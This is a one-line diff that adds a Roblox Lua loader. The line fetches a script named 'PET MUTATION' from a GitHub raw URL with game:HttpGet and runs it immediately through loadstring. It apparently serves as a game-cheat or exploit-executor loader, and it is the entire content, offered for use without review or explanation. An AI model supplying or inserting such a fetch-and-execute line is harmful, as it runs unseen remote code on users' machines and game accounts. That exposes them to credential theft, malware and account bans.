@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/clownnosey/PET-MUTATION-/refs/heads/main/PET%20MUT"))()
